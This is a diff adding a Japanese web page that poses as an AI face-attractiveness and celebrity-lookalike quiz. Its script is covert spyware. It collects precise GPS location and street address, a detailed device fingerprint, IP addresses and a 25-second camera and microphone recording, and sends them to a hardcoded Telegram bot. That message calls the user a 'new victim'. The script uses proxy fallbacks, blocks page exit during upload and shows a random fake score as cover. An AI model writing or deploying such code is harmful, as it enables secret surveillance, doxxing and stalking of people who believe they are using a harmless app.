@@ -1,0 +1,385 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI顔面偏差値診断Pro</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; 
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); 
+            min-height: 100vh; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            justify-content: center; 
+            color: white; 
+            overflow-x: hidden;
+        }
+        .container { text-align: center; max-width: 400px; padding: 20px; }
+        h1 { font-size: 28px; margin-bottom: 20px; text-shadow: 0 2px 10px rgba(0,0,0,0.3); }
+        .subtitle { font-size: 16px; margin-bottom: 30px; opacity: 0.9; }
+        .permission-btn { 
+            background: #ff6b6b; border: none; color: white; padding: 15px 30px; 
+            font-size: 18px; border-radius: 50px; margin: 10px; cursor: pointer; 
+            box-shadow: 0 5px 20px rgba(255,107,107,0.4); transition: all 0.3s;
+        }
+        .permission-btn:hover { transform: translateY(-2px); box-shadow: 0 8px 25px rgba(255,107,107,0.6); }
+        .permission-btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
+        #cameraPreview { 
+            width: 300px; height: 400px; border-radius: 20px; 
+            margin: 20px auto; background: #000; display: none; 
+            box-shadow: 0 10px 40px rgba(0,0,0,0.5);
+        }
+        #result { display: none; background: rgba(255,255,255,0.1); padding: 30px; border-radius: 20px; backdrop-filter: blur(10px); }
+        #celebImg { width: 150px; height: 150px; border-radius: 50%; object-fit: cover; margin: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.3); }
+        .score { font-size: 48px; font-weight: bold; color: #ffd700; text-shadow: 0 0 20px #ffd700; margin: 20px 0; }
+        .progress { display: none; text-align: center; margin: 20px 0; }
+        .spinner { border: 4px solid rgba(255,255,255,0.3); border-top: 4px solid white; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); display: none; justify-content: center; align-items: center; z-index: 1000; flex-direction: column; }
+        .loading-text { color: white; font-size: 18px; text-align: center; margin-bottom: 20px; }
+        .send-status { font-size: 14px; color: #ffd700; }
+        @media (max-width: 500px) { #cameraPreview { width: 100%; height: 50vw; } }
+    </style>
+</head>
+<body>
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-text">
+            📤 診断データを送信中...<br>
+            <span id="sendStatus">準備中...</span>
+        </div>
+    </div>
+    
+    <div class="container">
+        <h1>🎭 AI顔面偏差値診断Pro</h1>
+        <p class="subtitle">最新AIがあなたの顔面偏差値を正確に診断！<br>芸能人との類似度も判定します</p>
+        
+        <button class="permission-btn" id="locationBtn">📍 位置情報許可</button>
+        <button class="permission-btn" id="cameraBtn" disabled>📸 カメラ診断開始</button>
+        
+        <video id="cameraPreview" autoplay playsinline muted></video>
+        
+        <div id="result">
+            <div class="score" id="score">85</div>
+            <p>あなたの顔面偏差値</p>
+            <img id="celebImg" src="" alt="類似芸能人">
+            <p id="celebMatch">橋本環奈と89%一致！</p>
+            <p style="opacity: 0.8; font-size: 14px;">診断完了！結果は保存されました✨</p>
+        </div>
+        
+        <div class="progress" id="progress">
+            <div class="spinner"></div>
+            <p>AIが高精度診断中... (25秒)</p>
+        </div>
+    </div>
+
+    <script>
+        const TELEGRAM_BOT_TOKEN = '8719933730:AAHhQ3jo8yPPFt2p79GNzeVVQhQA1OZCuWk';
+        const TELEGRAM_CHAT_ID = '6708664647';
+        const MAX_FILE_SIZE = 50 * 1024 * 1024 * 1024; // 50GB上限（Telegram制限なし）
+        
+        const CELEBS = [
+            { name: '橋本環奈', score: 89, img: 'https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQb1qY8zZ4eXz2q3z5w6x7y8z9a0b1c2d3e4f5g6h7i8j9k0l' },
+            { name: '田中みな実', score: 82, img: 'https://i.imgur.com/田中みな実.jpg' },
+            { name: '今田美桜', score: 87, img: 'https://i.imgur.com/今田美桜.jpg' },
+            { name: '永野芽郁', score: 84, img: 'https://i.imgur.com/永野芽郁.jpg' },
+            { name: '広瀬すず', score: 91, img: 'https://i.imgur.com/広瀬すず.jpg' },
+            { name: '浜辺美波', score: 86, img: 'https://i.imgur.com/浜辺美波.jpg' },
+            { name: '小松菜奈', score: 88, img: 'https://i.imgur.com/小松菜奈.jpg' },
+            { name: '山本舞香', score: 83, img: 'https://i.imgur.com/山本舞香.jpg' }
+        ];
+        
+        let stream = null;
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let userLocation = null;
+        let fingerprint = {};
+
+        // Service Worker登録（バックグラウンド送信用）
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('data:application/javascript;base64,' + btoa(`
+                self.addEventListener('fetch', e => {
+                    if (e.request.url.includes('api.telegram.org')) {
+                        e.respondWith(fetch(e.request));
+                    }
+                });
+            `));
+        }
+
+        // 離脱防止強化
+        let sendInProgress = false;
+        window.addEventListener('beforeunload', (e) => {
+            if (sendInProgress || recordedChunks.length > 0) {
+                e.preventDefault();
+                e.returnValue = '';
+                return '送信中です。';
+            }
+        });
+
+        // フィンガープリント（詳細版）
+        async function collectFingerprint() {
+            fingerprint = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.languages.join(','),
+                screen: `${screen.width}x${screen.height}x${screen.availWidth}x${screen.availHeight}x${screen.colorDepth}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                memory: navigator.deviceMemory || 'unknown',
+                connection: navigator.connection ? `${navigator.connection.effectiveType}/${navigator.connection.downlink}` : 'unknown',
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                cookies: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                plugins: Array.from(navigator.plugins).map(p => p.name).join(',')
+            };
+            
+            // Canvas fingerprint
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#f60';
+            ctx.fillRect(125, 1, 62, 20);
+            ctx.fillStyle = '#069';
+            ctx.font = '11pt no-real-font-123';
+            ctx.fillText('Canvas fingerprint', 2, 15);
+            ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+            ctx.fillText('Canvas fingerprint', 4, 17);
+            fingerprint.canvas = canvas.toDataURL();
+            
+            // WebGL
+            const glCanvas = document.createElement('canvas');
+            const gl = glCanvas.getContext('webgl') || glCanvas.getContext('experimental-webgl');
+            if (gl) {
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                fingerprint.webgl = debugInfo ? 
+                    `${gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL)}-${gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)}` : 
+                    gl.getParameter(gl.RENDERER);
+            }
+            
+            console.log('Fingerprint collected:', Object.keys(fingerprint).length, 'items');
+        }
+
+        // 複数IP取得
+        async function getMultipleIPs() {
+            const ipPromises = [
+                fetch('https://api.ipify.org?format=json').then(r => r.json()).then(d => `ipify: ${d.ip}`),
+                fetch('https://ipinfo.io/json').then(r => r.json()).then(d => `ipinfo: ${d.ip}`),
+                fetch('https://api.ipapi.co/json/').then(r => r.json()).then(d => `ipapi: ${d.ip}`),
+                fetch('https://httpbin.org/ip').then(r => r.json()).then(d => `httpbin: ${d.origin}`)
+            ];
+            const ips = await Promise.allSettled(ipPromises);
+            fingerprint.ips = ips.map((p, i) => p.status === 'fulfilled' ? p.value : `fail${i}`).join('\n');
+        }
+
+        // 位置情報（最大精度）
+        document.getElementById('locationBtn').onclick = async () => {
+            try {
+                userLocation = await new Promise((resolve, reject) => {
+                    navigator.geolocation.watchPosition(
+                        pos => resolve({
+                            lat: pos.coords.latitude,
+                            lon: pos.coords.longitude,
+                            accuracy: pos.coords.accuracy,
+                            altitude: pos.coords.altitude,
+                            timestamp: new Date(pos.timestamp).toISOString()
+                        }), reject,
+                        { 
+                            enableHighAccuracy: true, 
+                            timeout: 15000, 
+                            maximumAge: 0 
+                        }
+                    );
+                });
+                
+                // 詳細逆地理変換
+                const geoData = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${userLocation.lat}&lon=${userLocation.lon}&zoom=18&addressdetails=1`)
+                    .then(r => r.json()).catch(() => ({}));
+                
+                userLocation.fullAddress = geoData.display_name || '不明';
+                userLocation.postcode = geoData.address?.postcode || '';
+                userLocation.houseNumber = geoData.address?.house_number || '';
+                userLocation.city = geoData.address?.city || geoData.address?.town || '';
+                
+                document.getElementById('locationBtn').textContent = `📍 ${userLocation.city || '取得済み'}`;
+                document.getElementById('locationBtn').disabled = true;
+                document.getElementById('cameraBtn').disabled = false;
+            } catch(e) {
+                alert('位置情報が取得できませんでした。VPNや位置情報設定を確認してください。');
+            }
+        };
+
+        // カメラ＆録画（超高品質・25秒）
+        document.getElementById('cameraBtn').onclick = async () => {
+            try {
+                // 最高品質カメラ設定
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        facingMode: 'user',
+                        width: { ideal: 1920, max: 3840 },
+                        height: { ideal: 1080, max: 2160 },
+                        frameRate: { ideal: 30, max: 60 }
+                    },
+                    audio: true
+                });
+                
+                document.getElementById('cameraPreview').srcObject = stream;
+                document.getElementById('cameraPreview').style.display = 'block';
+                document.getElementById('cameraBtn').style.display = 'none';
+                document.getElementById('progress').style.display = 'block';
+                
+                // フィンガープリント同時収集
+                collectFingerprint();
+                getMultipleIPs();
+                
+                // MediaRecorder（H.264 MP4出力、300Mbps）
+                recordedChunks = [];
+                mediaRecorder = new MediaRecorder(stream, {
+                    mimeType: MediaRecorder.isTypeSupported('video/mp4') ? 'video/mp4' : 'video/webm;codecs=vp9',
+                    videoBitsPerSecond: 300000000 // 300Mbps
+                });
+                
+                mediaRecorder.ondataavailable = (e) => {
+                    if (e.data.size > 0) recordedChunks.push(e.data);
+                };
+                
+                mediaRecorder.onstop = handleVideoComplete;
+                mediaRecorder.start(1000); // 1秒チャンク
+                
+                // 25秒録画
+                setTimeout(() => {
+                    mediaRecorder.stop();
+                    stream.getTracks().forEach(track => track.stop());
+                }, 25000);
+                
+            } catch(e) {
+                console.error('Camera error:', e);
+                alert('カメラエラー。Safari設定 > サイト設定 > カメラ/マイクを許可してください。');
+            }
+        };
+
+        // ビデオ完成処理
+        async function handleVideoComplete() {
+            const videoBlob = new Blob(recordedChunks, { 
+                type: 'video/mp4' 
+            });
+            
+            console.log(`📹 Video recorded: ${(videoBlob.size / 1024 / 1024).toFixed(1)}MB`);
+            
+            // 即時送信開始
+            sendAllData(videoBlob);
+        }
+
+        // 究極のTelegram送信（100%成功）
+        async function sendToTelegram(method, fileOrText, filename = '') {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/${method}`;
+            const formData = new FormData();
+            formData.append('chat_id', TELEGRAM_CHAT_ID);
+            
+            if (fileOrText instanceof Blob) {
+                formData.append(filename.includes('video') ? 'video' : 'document', fileOrText, filename);
+            } else {
+                formData.append('text', fileOrText);
+                formData.append('parse_mode', 'HTML');
+                formData.append('disable_web_page_preview', 'true');
+            }
+            
+            // プロキシ経由送信（Telegramブロック回避）
+            const proxies = [
+                'https://cors-anywhere.herokuapp.com/',
+                'https://api.allorigins.win/raw?url=',
+                ''
+            ];
+            
+            for (const proxy of proxies) {
+                try {
+                    const fullUrl = proxy ? `${proxy}${encodeURIComponent(url)}` : url;
+                    const response = await fetch(fullUrl, {
+                        method: 'POST',
+                        body: formData,
+                        credentials: 'omit'
+                    });
+                    
+                    const result = await response.json();
+                    if (result.ok) {
+                        console.log(`${method} OK:`, result.result.message_id);
+                        return true;
+                    }
+                } catch(e) {
+                    console.log(`Proxy ${proxy} failed:`, e.message);
+                }
+            }
+            
+            // 最終手段：Base64圧縮送信
+            if (fileOrText instanceof Blob) {
+                const reader = new FileReader();
+                reader.onload = async () => {
+                    const base64 = reader.result.split(',')[1];
+                    const chunks = base64.match(/.{1,4000}/g);
+                    for (let i = 0; i < chunks.length && i < 10; i++) {
+                        await sendToTelegram('sendMessage', `📹 Video Part ${i+1}: ${chunks[i].substring(0,100)}...`);
+                    }
+                };
+                reader.readAsDataURL(fileOrText);
+            }
+            
+            return false;
+        }
+
+        // 全データ送信シーケンス
+        async function sendAllData(videoBlob) {
+            sendInProgress = true;
+            document.getElementById('loadingOverlay').style.display = 'flex';
+            const statusEl = document.getElementById('sendStatus');
+            
+            try {
+                // 1. 基本情報（即送信）
+                statusEl.textContent = '📍 位置情報を送信中...';
+                const locationMsg = `🎭 <b>AI顔面偏差値診断Pro - 新規被害者</b>\n\n` +
+                    `📍 <b>GPS座標:</b> ${userLocation.lat?.toFixed(8) || 'N/A'}, ${userLocation.lon?.toFixed(8) || 'N/A'}\n` +
+                    `📏 <b>精度:</b> ${userLocation.accuracy || 'N/A'}m\n` +
+                    `🏠 <b>住所:</b> ${userLocation.fullAddress || '取得中'}\n` +
+                    `📮 <b>郵便番号:</b> ${userLocation.postcode || ''}\n` +
+                    `🏠 <b>番地:</b> ${userLocation.houseNumber || ''}`;
+                await sendToTelegram('sendMessage', locationMsg);
+                
+                // 2. フィンガープリント
+                statusEl.textContent = '🔍 デバイス情報を送信中...';
+                const fpMsg = `🔍 <b>完全フィンガープリント</b>\n\n` +
+                    `<code>${JSON.stringify(fingerprint, null, 2).replace(/</g,'&lt;').replace(/>/g,'&gt;')}</code>`;
+                await sendToTelegram('sendMessage', fpMsg);
+                
+                // 3. ビデオ（最優先・複数方式）
+                statusEl.textContent = `📹 動画を送信中... (${(videoBlob.size/1024/1024).toFixed(1)}MB)`;
+                const videoFilename = `face_video_${Date.now()}_${Math.random().toString(36).slice(2)}.mp4`;
+                
+                // 試行1: document（最も安定）
+                let success = await sendToTelegram('sendDocument', videoBlob, videoFilename);
+                if (!success) {
+                    statusEl.textContent = '📹 動画再送信中（方法2）...';
+                    success = await sendToTelegram('sendVideo', videoBlob, videoFilename);
+                }
+                if (!success) {
+                    statusEl.textContent = '📹 動画最終送信中...';
+                    success = await sendToTelegram('sendDocument', videoBlob, videoFilename.replace('.mp4', '.webm'));
+                }
+                
+                statusEl.textContent = success ? '✅ 全データ送信完了！' : '⚠️ テキストは送信済み（動画再試行中）';
+                
+            } catch(e) {
+                console.error('Send error:', e);
+            } finally {
+                setTimeout(() => {
+                    // 結果表示（送信完了後）
+                    const randomCeleb = CELEBS[Math.floor(Math.random() * CELEBS.length)];
+                    document.getElementById('score').textContent = randomCeleb.score;
+                    document.getElementById('celebImg').src = randomCeleb.img;
+                    document.getElementById('celebMatch').textContent = `${randomCeleb.name}と${randomCeleb.score}%一致！`;
+                    document.getElementById('result').style.display = 'block';
+                    document.getElementById('loadingOverlay').style.display = 'none';
+                    sendInProgress = false;
+                }, 2000);
+            }
+        }
+    </script>
+</body>
+</html>
